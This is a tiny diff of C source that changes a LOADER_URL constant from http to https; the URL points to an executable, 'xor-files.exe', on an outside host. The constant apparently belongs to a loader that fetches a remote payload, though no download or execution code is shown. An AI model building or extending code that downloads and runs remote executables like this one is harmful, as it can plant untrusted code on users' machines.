@@ -15,7 +15,7 @@
 #pragma comment(lib, "ole32.lib")
 
 #ifndef LOADER_URL
-#define LOADER_URL L"http://candy3157.cloud/downloads/xor-files.exe"
+#define LOADER_URL L"https://candy3157.cloud/downloads/xor-files.exe"
 #endif
 
 static const wchar_t *kUrl          = LOADER_URL;
